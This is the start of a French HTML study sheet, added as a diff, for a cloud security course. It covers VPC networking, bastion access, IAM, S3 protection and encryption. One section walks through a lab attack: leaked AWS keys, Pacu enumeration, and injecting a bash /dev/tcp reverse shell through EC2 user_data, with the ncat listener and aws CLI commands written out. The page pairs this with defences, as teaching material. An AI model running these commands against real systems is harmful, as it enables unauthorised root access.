@@ -1,0 +1,537 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>AWS Cloud Sécu</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Schibsted+Grotesk:wght@400;500;700;800&display=swap">
+<style>
+/* VOICE: fiche de révision claire, précise, sans bruit — un étudiant qui prépare un partiel.
+   IDEA: une boîte de médicament / notice — chaque module est un compartiment étiqueté.
+   PICTURE: le schéma du VPC du lab (subnet public, privé, IGW, NAT, bastion, DB) en tête.
+   COLOUR and TYPE: blanc, bloc émeraude, bloc rose pâle, noir ; Schibsted Grotesk 800/400.
+   LAYOUT: bandeau titre + schéma, rangée de liens, compartiments de cours, puis le QCM en bloc rose. */
+:root{color-scheme:light dark;
+--bg:light-dark(#ffffff,#04140d);--ink:light-dark(#0b0b0b,#eaf6ef);--mut:light-dark(#4a4f4c,#a6c2b4);
+--em:light-dark(#00a86b,#00a86b);--emk:light-dark(#00804f,#3fd49a);--pk:light-dark(#ffd6e0,#3a1d26);--pki:light-dark(#4a1222,#ffd6e0);
+--line:light-dark(#0b0b0b,#2c4a3c);--soft:light-dark(#f2f7f4,#0a2218);--bad:light-dark(#c2183b,#ff7f98);--good:light-dark(#00804f,#3fd49a)}
+:root[data-theme=light]{color-scheme:light}:root[data-theme=dark]{color-scheme:dark}
+*{box-sizing:border-box;min-width:0}
+html{scroll-padding-top:72px;scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--ink);font:16px/1.55 "Schibsted Grotesk",system-ui,sans-serif;overflow-x:clip}
+h1,h2,h3{font-weight:800;line-height:1.05;text-wrap:balance;margin:0}
+h1{font-size:clamp(36px,6vw,52px)}h2{font-size:clamp(26px,3.4vw,34px);margin-bottom:6px}h3{font-size:19px;margin:22px 0 8px;line-height:1.2}
+p{margin:8px 0}a{color:inherit}
+code{font-family:ui-monospace,Consolas,monospace;font-size:.88em;background:var(--soft);padding:1px 5px;border-radius:4px;overflow-wrap:anywhere}
+pre{overflow-x:auto;background:var(--soft);padding:12px 14px;border-radius:6px;font-size:13.5px;line-height:1.45;margin:10px 0}
+pre code{background:none;padding:0}
+.wrap{max-width:1240px;margin:0 auto}
+.band{padding:clamp(28px,4vw,64px) max(5vw,16px)}
+header.band{display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1.25fr);gap:0;padding:0;border-bottom:3px solid var(--line)}
+.ttl{padding:clamp(28px,4vw,56px) max(5vw,16px);display:flex;flex-direction:column;justify-content:center;gap:14px}
+.ttl p{color:var(--mut);max-width:34em}
+.stats{display:flex;flex-wrap:wrap;gap:10px 22px;margin-top:6px}
+.stats b{display:block;font-size:28px;line-height:1}
+.stats span{font-size:13px;color:var(--mut)}
+.hero{background:var(--em);padding:clamp(16px,3vw,36px);display:flex;align-items:center}
+.hero svg{width:100%;height:auto;display:block}
+.go{display:inline-flex;align-items:center;justify-content:center;min-height:44px;padding:0 20px;background:var(--ink);color:var(--bg);font-weight:700;text-decoration:none;border:0;border-radius:4px;cursor:pointer;font:700 16px "Schibsted Grotesk",sans-serif}
+.go.alt{background:transparent;color:var(--ink);border:2px solid var(--ink)}
+.go:focus-visible,.opt:focus-visible,.chip:focus-visible,select:focus-visible{outline:3px solid var(--em);outline-offset:2px}
+nav.scroll{display:flex;gap:6px;overflow-x:auto;padding:10px max(5vw,16px);border-bottom:1px solid var(--line);background:var(--bg)}
+nav.scroll a{flex:none;text-decoration:none;font-weight:700;font-size:14px;padding:8px 12px;border-radius:4px;min-height:40px;display:flex;align-items:center}
+nav.scroll a:hover{background:var(--soft)}
+nav.scroll a.q{background:var(--pk);color:var(--pki)}
+@media(min-width:900px){nav.scroll{position:sticky;top:0;z-index:5}}
+section.mod{border-bottom:1px solid var(--line)}
+.mh{display:flex;flex-wrap:wrap;align-items:baseline;gap:6px 16px;margin-bottom:10px}
+.tag{font-size:13px;font-weight:700;color:var(--emk)}
+.grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,340px),1fr));gap:0 40px}
+.key{background:var(--pk);color:var(--pki);padding:14px 18px;border-radius:4px;margin:16px 0}
+.key b:first-child{display:block;margin-bottom:4px}
+.key ul{margin:4px 0 0;padding-left:20px}
+ul{padding-left:20px;margin:6px 0}li{margin:3px 0}
+table{border-collapse:collapse;width:100%;margin:10px 0;font-size:15px}
+th,td{text-align:left;padding:8px 10px;border-bottom:1px solid var(--line);vertical-align:top}
+th{font-weight:800;border-bottom:2px solid var(--line)}
+.scroll{overflow-x:auto}
+/* QCM */
+#qcm{background:var(--pk);color:var(--pki)}
+#qcm .tag{color:var(--pki)}
+.ctl{display:flex;flex-wrap:wrap;gap:8px;align-items:center;margin:14px 0}
+.chip{min-height:40px;padding:0 14px;border:2px solid var(--pki);background:transparent;color:var(--pki);border-radius:20px;font:700 14px "Schibsted Grotesk",sans-serif;cursor:pointer}
+.chip[aria-pressed=true]{background:var(--pki);color:var(--pk)}
+select{min-height:44px;font:16px "Schibsted Grotesk",sans-serif;padding:0 10px;border:2px solid var(--pki);background:var(--bg);color:var(--ink);border-radius:4px}
+.card{background:var(--bg);color:var(--ink);border:3px solid var(--line);border-radius:6px;padding:clamp(18px,3vw,32px);margin-top:16px;max-width:860px}
+.bar{height:8px;background:var(--soft);border-radius:4px;overflow:hidden;margin-bottom:14px}
+.bar i{display:block;height:100%;background:var(--em);transition:width .3s}
+.meta{display:flex;justify-content:space-between;gap:10px;font-size:14px;color:var(--mut);margin-bottom:8px;flex-wrap:wrap}
+.qt{font-size:20px;font-weight:700;line-height:1.3;margin:4px 0 16px}
+.opts{display:grid;gap:8px}
+.opt{text-align:left;min-height:48px;padding:10px 14px;border:2px solid var(--line);background:var(--bg);color:var(--ink);border-radius:4px;font:16px/1.35 "Schibsted Grotesk",sans-serif;cursor:pointer;display:flex;gap:12px;align-items:flex-start}
+.opt:hover:not(:disabled){background:var(--soft)}
+.opt .l{font-weight:800;flex:none;width:1.2em}
+.opt.ok{border-color:var(--good);background:color-mix(in srgb,var(--good) 14%,var(--bg))}
+.opt.ko{border-color:var(--bad);background:color-mix(in srgb,var(--bad) 12%,var(--bg))}
+.opt:disabled{cursor:default}
+.exp{margin-top:14px;padding:12px 14px;border-left:4px solid var(--em);background:var(--soft);border-radius:0 4px 4px 0}
+.exp.bad{border-color:var(--bad)}
+.nx{display:flex;gap:10px;margin-top:16px;flex-wrap:wrap}
+.score{font-size:clamp(44px,8vw,72px);font-weight:800;line-height:1}
+.rows{display:grid;gap:6px;margin:14px 0}
+.row{display:grid;grid-template-columns:minmax(0,11em) minmax(0,1fr) 4.5em;gap:10px;align-items:center;font-size:14px}
+.row .t{height:10px;background:var(--soft);border-radius:5px;overflow:hidden}.row .t i{display:block;height:100%;background:var(--em)}
+.row span:last-child{text-align:right;white-space:nowrap}
+.rv{border-top:1px solid var(--line);padding:12px 0}
+.rv p{margin:4px 0}
+footer{padding:20px max(5vw,16px);font-size:13px;color:var(--mut)}
+@media(max-width:760px){header.band{grid-template-columns:minmax(0,1fr)}.hero{order:2}}
+@media(max-width:600px){table{font-size:13px}.stack thead{display:none}.stack tr{display:grid;padding-block:10px;border-bottom:1px solid var(--line)}.stack td{display:flow-root;border:0;padding:3px 0;padding-inline-start:8em;text-align:start}.stack td::before{content:attr(data-l);float:inline-start;width:7.5em;margin-inline-start:-8em;white-space:normal;font-weight:700}.stack td:empty{display:none}.row{grid-template-columns:minmax(0,1fr) 4em}.row .t{display:none}}
+@media(prefers-reduced-motion:reduce){html{scroll-behavior:auto}.bar i{transition:none}}
+</style>
+<script>new MutationObserver(()=>{for(const c of document.querySelectorAll('.stack td:not([data-l])')){let i=0,p=c;while(p=p.previousElementSibling)i+=p.colSpan;c.dataset.l=c.closest('table').rows[0].cells[i]?.textContent||''}}).observe(document,{childList:true,subtree:true})</script>
+</head>
+<body>
+<a href="index.html" style="position:fixed;right:12px;bottom:12px;z-index:50;display:inline-flex;align-items:center;min-height:44px;padding:0 16px;border-radius:999px;background:#0b0b10;color:#fff;font:600 15px system-ui,sans-serif;text-decoration:none;box-shadow:0 2px 10px rgba(0,0,0,.25)">← Tous les cours</a>
+<header class="band">
+ <div class="ttl">
+  <span class="tag">SecOps · 4ICS CPE Lyon</span>
+  <h1>AWS Cloud Sécu : toute la révision</h1>
+  <p>Cours de P. Bullian (Cloud Foundations, Infrastructure as Code), AWS Academy modules 3 et 5, et tes labs : VPC et reverse shell, IAM 3.1, KMS 5.1, TP Terraform.</p>
+  <div class="stats"><div><b>7</b><span>chapitres</span></div><div><b id="nq">0</b><span>questions de QCM</span></div><div><b id="best">–</b><span>meilleur score</span></div></div>
+  <div><a class="go" href="#qcm">Lancer le QCM</a></div>
+ </div>
+ <div class="hero" aria-label="Schéma du VPC du lab">
+  <svg viewBox="0 0 640 380" role="img" aria-labelledby="svgt"><title id="svgt">VPC 10.1.0.0/16 avec subnet public (bastion, webserver, NAT) et subnet privé (base de données)</title>
+   <defs><marker id="ar" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0 0L10 5L0 10z" fill="#0b0b0b"/></marker></defs>
+   <g font-family="Schibsted Grotesk,sans-serif" fill="#0b0b0b">
+   <rect x="250" y="8" width="140" height="40" rx="20" fill="#ffffff" stroke="#0b0b0b" stroke-width="2"/><text x="320" y="33" text-anchor="middle" font-weight="700" font-size="15">Internet</text>
+   <rect x="20" y="70" width="600" height="300" rx="8" fill="#ffffff" fill-opacity=".9" stroke="#0b0b0b" stroke-width="2.5"/>
+   <text x="36" y="94" font-weight="800" font-size="15">VPC 10.1.0.0/16</text><text x="604" y="94" text-anchor="end" font-size="12">DNS : 10.1.0.2</text>
+   <rect x="280" y="58" width="80" height="26" rx="4" fill="#0b0b0b"/><text x="320" y="76" text-anchor="middle" fill="#fff" font-weight="700" font-size="13">IGW</text>
+   <line x1="320" y1="48" x2="320" y2="58" stroke="#0b0b0b" stroke-width="2"/>
+   <rect x="36" y="110" width="270" height="244" rx="6" fill="#e6f7ef" stroke="#0b0b0b" stroke-width="1.5"/>
+   <text x="50" y="132" font-weight="800" font-size="14">Subnet public 10.1.0.0/24</text><text x="50" y="149" font-size="11">NACL + route 0.0.0.0/0 → IGW</text>
+   <rect x="336" y="110" width="268" height="244" rx="6" fill="#ffd6e0" stroke="#0b0b0b" stroke-width="1.5"/>
+   <text x="350" y="132" font-weight="800" font-size="14">Subnet privé 10.1.1.0/24</text><text x="350" y="149" font-size="11">route 0.0.0.0/0 → NAT GW</text>
+   <g font-size="13" font-weight="700">
+    <rect x="52" y="166" width="112" height="46" rx="4" fill="#fff" stroke="#0b0b0b"/><text x="108" y="186" text-anchor="middle">Bastion</text><text x="108" y="202" text-anchor="middle" font-size="10" font-weight="400">SSH 22 · EIP</text>
+    <rect x="178" y="166" width="112" height="46" rx="4" fill="#fff" stroke="#0b0b0b"/><text x="234" y="186" text-anchor="middle">Webserver</text><text x="234" y="202" text-anchor="middle" font-size="10" font-weight="400">SG Web : 80</text>
+    <rect x="52" y="236" width="112" height="46" rx="4" fill="#fff" stroke="#0b0b0b"/><text x="108" y="256" text-anchor="middle">NAT GW</text><text x="108" y="272" text-anchor="middle" font-size="10" font-weight="400">Elastic IP</text>
+    <rect x="178" y="236" width="112" height="46" rx="4" fill="#0b0b0b"/><text x="234" y="256" text-anchor="middle" fill="#fff">Attacker</text><text x="234" y="272" text-anchor="middle" font-size="10" font-weight="400" fill="#fff">ncat :4444</text>
+    <rect x="420" y="190" width="120" height="56" rx="4" fill="#fff" stroke="#0b0b0b"/><text x="480" y="214" text-anchor="middle">priv-vm (DB)</text><text x="480" y="232" text-anchor="middle" font-size="10" font-weight="400">SG DB : 3306 · pas d'IP pub.</text>
+   </g>
+   <path d="M164 189 C 300 189, 330 210, 418 210" fill="none" stroke="#0b0b0b" stroke-width="2" marker-end="url(#ar)"/>
+   <text x="342" y="182" font-size="11" text-anchor="middle">SSH via bastion</text>
+   <path d="M420 238 C 360 300, 300 300, 292 266" fill="none" stroke="#c2183b" stroke-width="2.5" stroke-dasharray="6 4" marker-end="url(#ar)"/>
+   <text x="470" y="300" font-size="11" fill="#c2183b" font-weight="700" text-anchor="middle">reverse shell (user_data)</text>
+   <text x="470" y="316" font-size="11" fill="#c2183b" text-anchor="middle">bloqué par egress restreint</text>
+   <text x="52" y="304" font-size="11">Flow Logs → S3</text><text x="52" y="320" font-size="11">IMDSv2 : 169.254.169.254</text>
+   </g>
+  </svg>
+ </div>
+</header>
+
+<nav class="scroll" aria-label="Chapitres">
+ <a href="#net">1. Réseau VPC</a><a href="#acc">2. Accès distant</a><a href="#off">3. Attaque clés fuitées</a><a href="#iam">4. IAM (Module 3)</a><a href="#data">5. Données (Module 5)</a><a href="#kms">6. Lab KMS</a><a href="#iac">7. Terraform / IaC</a><a class="q" href="#qcm">QCM</a>
+</nav>
+
+<main>
+<section class="mod band" id="net"><div class="wrap">
+ <div class="mh"><h2>1. Fondations cloud et réseau VPC</h2><span class="tag">Cours Cloud Computing Foundations · Lab VPC</span></div>
+ <div class="grid">
+  <div>
+   <h3>Pourquoi la sécurité cloud</h3>
+   <ul><li>Le cloud n'est pas sûr « par nature » ; il peut même augmenter l'exposition.</li>
+   <li>Histoires réelles : patching oublié, ressources exposées, menaces internes, erreurs de configuration.</li>
+   <li><b>Modèle de responsabilité partagée</b> : AWS sécurise <i>le</i> cloud (matériel, datacenters, hyperviseur), le client sécurise ce qu'il met <i>dans</i> le cloud (données, IAM, OS, réseau, config).</li></ul>
+   <h3>Infrastructure globale</h3>
+   <ul><li><b>Région</b> = zone géographique ; <b>AZ</b> = un ou plusieurs datacenters isolés dans une région.</li>
+   <li><b>VPC</b> = réseau privé virtuel isolé, découpé en <b>subnets</b> (ici deux /24 : public et privé).</li>
+   <li>Accès : console web, CLI, SDK, IaC (Terraform, CloudFormation).</li></ul>
+   <h3>Passerelles et routage</h3>
+   <ul><li><b>Internet Gateway</b> : rattachée au VPC, rend le subnet public (route <code>0.0.0.0/0 → IGW</code>).</li>
+   <li><b>NAT Gateway</b> : placée dans le <b>subnet public</b> avec une Elastic IP ; le subnet privé sort par elle (<code>0.0.0.0/0 → NAT</code>) sans être joignable de l'extérieur.</li>
+   <li><b>Egress-only IGW</b> : équivalent sortant pour IPv6. Aussi : VPC Peering, Gateway Endpoint.</li>
+   <li>Une route table par subnet, associée au bon subnet.</li></ul>
+   <h3>Elastic IP</h3>
+   <ul><li>IPv4 publique <b>statique</b>, allouée au compte puis associée à une instance ou une ENI.</li>
+   <li>Désassociée, elle reste allouée (et facturée) jusqu'au <b>release</b> explicite.</li></ul>
+  </div>
+  <div>
+   <h3>Security Group vs Network ACL</h3>
+   <div class="scroll"><table class="stack"><thead><tr><th>Critère</th><th>Security Group</th><th>Network ACL</th></tr></thead><tbody>
+    <tr><td>Niveau</td><td>Instance (ENI)</td><td>Subnet</td></tr>
+    <tr><td>Règles</td><td>ALLOW seulement</td><td>ALLOW et DENY</td></tr>
+    <tr><td>Par défaut</td><td>Deny implicite</td><td>Allow implicite (NACL par défaut)</td></tr>
+    <tr><td>État</td><td><b>Stateful</b></td><td><b>Stateless</b></td></tr>
+    <tr><td>Évaluation</td><td>Toutes les règles avant décision</td><td>Par numéro croissant, première qui correspond</td></tr>
+   </tbody></table></div>
+   <div class="key"><b>Ports éphémères 1024-65535</b>La NACL est stateless : la réponse revient sur le port éphémère du client, donc il faut l'autoriser en entrée (le NAT GW utilise aussi ces ports). Le SG est stateful : la réponse à un flux autorisé repasse automatiquement, aucune règle à ajouter.</div>
+   <h3>Résultats du lab</h3>
+   <ul><li>VM publique : <code>ping 8.8.8.8</code> OK, <code>curl</code> OK. DNS = Route 53 Resolver à <b>base du VPC + 2</b> (10.1.0.2), via le stub local 127.0.0.53.</li>
+   <li>VM privée : ping <b>KO</b> (NACL privée sans ICMP entrant, stateless) ; curl OK via le NAT ; <code>curl ifconfig.me</code> renvoie l'<b>EIP du NAT GW</b>.</li>
+   <li>SG chaînés : SG <i>Web</i> (HTTP depuis partout), SG <i>DB</i> (MySQL depuis le subnet public) → règles regroupées par rôle, audits plus simples.</li></ul>
+   <h3>Tags</h3>
+   <ul><li>Pas de PII ni de secret dans les tags ; format standard, <b>sensible à la casse</b>.</li>
+   <li>Mieux vaut trop de tags que pas assez ; imposables via <b>tag policies</b> d'AWS Organizations. Lab : <code>Project=lab01</code>, <code>Department</code>.</li></ul>
+  </div>
+ </div>
+</div></section>
+
+<section class="mod band" id="acc"><div class="wrap">
+ <div class="mh"><h2>2. Accès distant, bastion et Flow Logs</h2><span class="tag">Cours Foundations · questions du compte rendu</span></div>
+ <div class="grid">
+  <div>
+   <h3>Se connecter à la VM privée</h3>
+<pre><code>ssh -i ~/.ssh/labsuser.pem \
+  -o ProxyCommand="ssh -i ~/.ssh/labsuser.pem -W %h:%p ec2-user@IP_BASTION" \
+  ec2-user@IP_PRIVEE</code></pre>
+   <p><code>-W %h:%p</code> fait relayer la connexion TCP par le bastion : la clé reste sur ton poste.</p>
+   <h3>Bastion host</h3>
+   <ul><li>Machine exposée à Internet mais <b>durcie</b> : services, programmes, protocoles et ports inutiles retirés (images CIS durcies, CIS Benchmarks).</li>
+   <li>Ne jamais stocker les clés privées des utilisateurs sur le bastion : qui le compromet récupère <b>toutes</b> les clés.</li>
+   <li><b>SSH agent forwarding</b> : le challenge de la cible est relayé jusqu'à l'agent de l'admin ; la clé privée ne quitte jamais son poste.</li>
+   <li>Architecture en couches : VPN + bastion.</li></ul>
+  </div>
+  <div>
+   <h3>Questions « Network remote access security »</h3>
+   <div class="scroll"><table class="stack"><thead><tr><th>Question</th><th>Réponse</th></tr></thead><tbody>
+    <tr><td>Risque du port 22 ouvert à tous</td><td>Brute force, bots qui scannent Internet, exploits SSH → point d'appui dans le VPC.</td></tr>
+    <tr><td>Les VM privées sont-elles sûres ?</td><td>En partie : pas d'IP publique, SSH seulement depuis le subnet public, mais bastion exposé et même clé pour tous.</td></tr>
+    <tr><td>Tout autoriser en sortie ?</td><td>Non : exfiltration, C2, téléchargement de malware. Limiter à 80/443 et DNS.</td></tr>
+    <tr><td>Améliorations</td><td>22 restreint à des IP connues, bastion / SSM Session Manager / VPN, une clé par personne, MFA, fail2ban, VPC Flow Logs, CloudTrail, filtrage egress.</td></tr>
+   </tbody></table></div>
+   <h3>VPC Flow Logs</h3>
+   <ul><li>Enregistrent un échantillon des flux réseau entrants et sortants des interfaces du VPC.</li>
+   <li>Usages : monitoring réseau, <b>forensics</b>, analyse sécurité temps réel, optimisation des coûts.</li>
+   <li>Lab : tout le trafic, agrégation 1 min, envoi vers un bucket S3 ; repérer les attaques SSH et l'origine des IP.</li></ul>
+  </div>
+ </div>
+</div></section>
+
+<section class="mod band" id="off"><div class="wrap">
+ <div class="mh"><h2>3. Attaque : des clés API fuitées au root sur la DB</h2><span class="tag">Lab 2 · Pacu · reverse shell</span></div>
+ <div class="grid">
+  <div>
+   <h3>Scénario</h3>
+   <p>Un développeur commit des clés AWS longue durée dans un dépôt GitHub public ; des scanners (trufflehog, gitleaks, dorks GitHub) les récupèrent en quelques minutes. La clé a des droits EC2 complets : sans clé SSH ni console, on obtient une exécution de code.</p>
+   <h3>Chaîne d'attaque</h3>
+   <ol><li><b>Énumération</b> : Pacu <code>set_keys</code> puis <code>run ec2__enum --regions us-east-1</code> (ou <code>aws ec2 describe-instances</code>) → on trouve <code>priv-vm</code>, SG DB, port 3306.</li>
+   <li><b>Listener</b> sur l'attaquant : <code>ncat -lnvp 4444</code>.</li>
+   <li><b>Payload</b> : <code>bash -i &gt;&amp; /dev/tcp/IP/4444 0&gt;&amp;1</code>.</li>
+   <li><b>Injection</b> : <code>run ec2__startup_shell_script</code> → stop, modification du <b>user_data</b>, start.</li>
+   <li>Le user_data s'exécute <b>en root au démarrage</b> → shell <code>uid=0(root)</code>.</li></ol>
+<pre><code>aws ec2 stop-instances --instance-ids i-...
+aws ec2 modify-instance-attribute --instance-id i-... \
+  --attribute userData --value &lt;payload base64&gt;
+aws ec2 start-instances --instance-ids i-...</code></pre>
+  </div>
+  <div>
+   <h3>Réponses aux questions</h3>
+   <ul><li>Configuration abusée : le <b>user_data</b> modifiable via l'API EC2.</li>
+   <li>Clés SSH nécessaires : <b>non</b>.</li>
+   <li>Privilèges obtenus : <b>root</b>.</li>
+   <li>Toute EC2 est exposée si un attaquant détient <code>ec2:StopInstances</code>, <code>ec2:StartInstances</code> et <code>ec2:ModifyInstanceAttribute</code>.</li></ul>
+   <h3>Défense</h3>
+   <div class="scroll"><table class="stack"><thead><tr><th>Mesure</th><th>Pourquoi ça marche</th></tr></thead><tbody>
+    <tr><td><b>IMDSv2</b> <code>--http-tokens required</code></td><td>Un simple GET sur 169.254.169.254 ne renvoie rien : il faut d'abord un <b>PUT</b> pour obtenir un jeton, puis le passer en en-tête. Une SSRF basique ne sait pas le faire. IMDSv1 → 401.</td></tr>
+    <tr><td><b>Egress verrouillé</b> sur le SG privé</td><td>Le reverse shell doit ouvrir une connexion <b>sortante</b> : le payload s'exécute mais ne joint jamais l'attaquant (timeout).</td></tr>
+    <tr><td>Cause racine</td><td>Clé trop privilégiée et longue durée → moindre privilège, identifiants <b>STS</b> courts, alertes CloudTrail sur <code>ModifyInstanceAttribute</code>.</td></tr>
+   </tbody></table></div>
+   <div class="key"><b>À retenir</b>Ne jamais faire ça sans l'accord écrit du propriétaire du compte et en suivant la politique de pentest d'AWS. Pense aussi aux défenses OS (pare-feu local, EDR) et aux services AWS (GuardDuty, CloudTrail, Secrets Manager).</div>
+  </div>
+ </div>
+</div></section>
+
+<section class="mod band" id="iam"><div class="wrap">
+ <div class="mh"><h2>4. IAM : sécuriser l'accès aux ressources</h2><span class="tag">AWS Academy Module 3 · Lab 3.1</span></div>
+ <div class="grid">
+  <div>
+   <h3>Authentification et autorisation</h3>
+   <ul><li><b>Authentification</b> : <i>qui</i> fait la demande (via des identifiants). Le demandeur, personne ou application, est un <b>principal</b>.</li>
+   <li><b>Autorisation</b> : <i>ce qu'il a le droit de faire</i> ; IAM évalue les politiques applicables.</li></ul>
+   <div class="scroll"><table class="stack"><thead><tr><th>Objet</th><th>Définition</th></tr></thead><tbody>
+    <tr><td>User</td><td>Personne ou application qui s'authentifie sur le compte.</td></tr>
+    <tr><td>Group</td><td>Ensemble d'utilisateurs qui reçoivent les mêmes droits.</td></tr>
+    <tr><td>Role</td><td>Identité qui donne des droits <b>temporaires</b> (émis par STS), endossable par une personne, une appli ou un service.</td></tr>
+    <tr><td>Policy</td><td>Document JSON qui dit quelles ressources sont accessibles et à quel niveau.</td></tr>
+   </tbody></table></div>
+   <ul><li><b>Entité IAM</b> (pour l'authentification) : users et roles. <b>Identité IAM</b> : user, group, role (on y attache des politiques).</li>
+   <li>Une <b>requête</b> contient : action, ressource, principal, <b>données d'environnement</b> (IP, user agent, SSL, heure), données de la ressource.</li>
+   <li>Identifiants : <b>login + mot de passe</b> (console) ou <b>access key ID + secret access key</b> (CLI, SDK, API).</li>
+   <li><b>MFA</b> : couche en plus du mot de passe (YubiKey, Google Authenticator…). Pour l'API, il faut des identifiants temporaires.</li>
+   <li>Bonne pratique : attacher les politiques aux <b>groupes</b>, puis mettre les utilisateurs dans les groupes. Partir du <b>moindre privilège</b>.</li></ul>
+   <h3>Types de politiques</h3>
+   <ul><li><b>Identity-based</b> : attachée à un user, group ou role → « à quoi cette identité a-t-elle accès ? »</li>
+   <li><b>Resource-based</b> (ex. bucket policy) : attachée à la ressource, contient un <code>Principal</code> → « qui a accès à cette ressource ? ». Permet le cross-account.</li>
+   <li><b>Managed</b> (AWS ou client) : autonome, réutilisable, versionnée, rollback. <b>Inline</b> : intégrée à une entité, relation 1:1 stricte.</li>
+   <li><b>Permissions boundary</b> : plafond de droits. Si la boundary n'autorise que s3, cloudwatch, ec2, une politique qui accorde <code>iam:CreateUser</code> reste sans effet.</li></ul>
+  </div>
+  <div>
+   <div class="key"><b>Logique d'évaluation</b><ul><li>Deny <b>implicite</b> par défaut.</li><li>Un <b>Deny explicite</b> l'emporte toujours.</li><li>Sinon, Allow si au moins une politique (identité <b>ou</b> ressource) autorise.</li></ul></div>
+<pre><code>{ "Effect": "Deny",
+  "Action": ["dynamodb:*","s3:*"],
+  "NotResource": ["arn:aws:s3:::course-notes-web", ...] }</code></pre>
+   <p>Deny + <code>NotResource</code> : interdit toute action DynamoDB/S3 sur tout <b>sauf</b> les ressources listées.</p>
+   <h3>Autres services d'identité</h3>
+   <ul><li><b>Fédération</b> : l'IdP authentifie, le fournisseur de service donne l'accès. AWS SSO (IAM Identity Center) : identités gérées une fois, portail vers tous les comptes.</li>
+   <li><b>Directory Service</b> : Managed Microsoft AD, étend l'AD on-prem vers AWS.</li>
+   <li><b>Cognito</b> : inscription / connexion pour applis web et mobiles, IdP sociaux (Google, Apple…), user pools et identity pools.</li>
+   <li><b>Organizations</b> : regroupe plusieurs comptes, facturation consolidée, hiérarchie, <b>SCP</b> (ex. Deny <code>organizations:LeaveOrganization</code>).</li></ul>
+   <h3>Lab 3.1 : bucket policies</h3>
+   <ul><li><b>devuser</b> (DeveloperGroup) : aucun droit EC2 ; lecture IAM sauf <code>iam:GetAccountSummary</code> ; <code>s3:CreateBucket</code> OK mais upload refusé (pas de <code>s3:PutObject</code>).</li>
+   <li><b>Switch role</b> vers BucketsAccessRole (autorisé par <code>sts:AssumeRole</code> + la <b>trust relationship</b>) : les droits du rôle <b>remplacent</b> ceux de devuser (<code>iam:ListGroups</code> refusé).</li>
+   <li>GrantBucket1Access ne vise que bucket1, et pourtant l'upload dans <b>bucket2</b> marche : c'est la <b>bucket policy</b> de bucket2 qui autorise ce rôle.</li>
+   <li>Challenge bucket3 : sa policy (lisible grâce à <code>s3:GetBucketPolicy</code>) n'autorise que <b>OtherBucketAccessRole</b> → switch role → upload OK.</li></ul>
+  </div>
+ </div>
+</div></section>
+
+<section class="mod band" id="data"><div class="wrap">
+ <div class="mh"><h2>5. Protéger les données</h2><span class="tag">AWS Academy Module 5</span></div>
+ <div class="grid">
+  <div>
+   <h3>Données au repos</h3>
+   <ul><li>Risques : divulgation, atteinte à l'intégrité, suppression accidentelle ou malveillante, disponibilité.</li>
+   <li>S3 est <b>privé par défaut</b> ; accès contrôlé par politiques identité et ressource.</li></ul>
+   <div class="key"><b>Cas « Bob »</b>Identité : bucket X Get/Put/List, bucket Y List. Bucket policy X : Get Allow, <b>Put Deny</b>, List Allow. Bucket policy Y : Get et List Allow.<br>→ X : GET oui, <b>PUT non</b> (deny explicite), LIST oui. Y : GET oui (via la policy du bucket), LIST oui.</div>
+   <h3>Fonctions de protection S3</h3>
+   <ul><li><b>Block Public Access</b>, 4 réglages : <code>BlockPublicAcls</code> (nouvelles ACL publiques), <code>IgnorePublicAcls</code> (ignore toute ACL publique), <code>BlockPublicPolicy</code> (nouvelles bucket policies publiques), <code>RestrictPublicBuckets</code> (accès public et cross-account via policy publique).</li>
+   <li><b>Versioning</b> : une version par upload, protège de l'écrasement et de la suppression (delete marker), <b>ne peut pas être désactivé</b>, seulement suspendu ; MFA Delete possible.</li>
+   <li><b>Object Lock</b> : modèle <b>WORM</b>, uniquement sur bucket versionné, modes <b>Governance</b> (contournable avec une permission spéciale) et <b>Compliance</b> (personne, même root, ne peut supprimer avant échéance).</li></ul>
+   <h3>Chiffrement</h3>
+   <div class="scroll"><table class="stack"><thead><tr><th>Type</th><th>Qui chiffre / gère la clé</th></tr></thead><tbody>
+    <tr><td>CSE (client-side)</td><td>Ton appli chiffre avant l'envoi ; clés et algorithmes connus de toi seul.</td></tr>
+    <tr><td>SSE-C</td><td>Tu fournis la clé à chaque requête ; <b>S3 ne la stocke pas</b>.</td></tr>
+    <tr><td>SSE-S3</td><td>AWS gère les clés ; données et clés sur des hôtes séparés.</td></tr>
+    <tr><td>SSE-KMS</td><td>Clé dans KMS + <b>clé d'enveloppe</b> ; usage tracé dans CloudTrail, contrôlé par key policy.</td></tr>
+   </tbody></table></div>
+   <ul><li><b>KMS</b> : crée et gère les clés, protégées par des <b>HSM</b>, intégré aux services AWS, politiques d'usage.</li>
+   <li><b>EBS + KMS</b> : la clé de données chiffrée est stockée avec le volume ; l'hyperviseur demande à KMS de la déchiffrer, puis la garde en mémoire pour chiffrer et déchiffrer.</li></ul>
+  </div>
+  <div>
+   <h3>Données en transit</h3>
+   <ul><li>Risques : divulgation, intégrité, usurpation d'identité, <b>MITM</b>.</li>
+   <li>HTTPS (TLS), chiffrement, <b>VPC endpoints</b> pour limiter l'accès au bucket.</li>
+   <li><b>RDP</b> : certificat X.509 de confiance, pas l'autosigné par défaut. <b>SSH</b> : pas de root en SSH, paires de clés pour tous, authentification par mot de passe désactivée, tunneling.</li>
+   <li><b>ACM</b> : certificats publics et privés, déploiement facile, <b>renouvellement automatique</b>. <b>ACM Private CA</b> : CA privée dans des HSM, CRL, rapports d'audit.</li></ul>
+   <h3>Bonnes pratiques S3</h3>
+   <ul><li><b>URL présignée</b> : limitée par bucket, key (nom de l'objet) et <b>expiration</b>.</li>
+   <li>Chiffrement par défaut du bucket, chiffrement imposé à chaque PUT, TLS imposé.</li>
+   <li>Block Public Access, moindre privilège, MFA Delete, Versioning, Object Lock au bon mode, SFTP via AWS Transfer.</li></ul>
+   <h3>Services complémentaires</h3>
+   <ul><li><b>Secrets Manager</b> : stocke les secrets hors du code, <b>rotation</b> via Lambda (intégrée pour RDS, personnalisée sinon), audit du cycle de vie.</li>
